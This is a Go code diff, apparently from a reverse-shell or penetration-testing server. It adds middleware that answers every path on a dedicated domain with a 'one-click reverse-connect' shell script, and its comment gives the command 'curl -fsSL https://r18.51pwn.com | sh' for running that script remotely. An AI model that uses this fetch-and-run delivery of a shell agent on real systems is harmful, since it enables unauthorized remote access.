@@ -112,6 +112,22 @@ func main() {
 
 	r := gin.Default()
 
+	// 脚本专用域名（默认 r18.51pwn.com）：该 Host 下任何路径都直接返回一键回连脚本，
+	// 远端执行 curl -fsSL https://r18.51pwn.com | sh 即可，无需知道具体路径。
+	r.Use(func(c *gin.Context) {
+		host := c.Request.Host
+		if i := strings.LastIndex(host, ":"); i > 0 {
+			host = host[:i]
+		}
+		if h := rsh.AgentHost(); h != "" && strings.EqualFold(host, h) {
+			c.Header("Cache-Control", "no-cache")
+			c.Data(http.StatusOK, "text/x-shellscript; charset=utf-8", rshAgentScript)
+			c.Abort()
+			return
+		}
+		c.Next()
+	})
+
 	// 登录 / 初始化 / 帐号管理（这几条本身不需要登录）
 	api := r.Group("/api")
 	auth.Register(api)
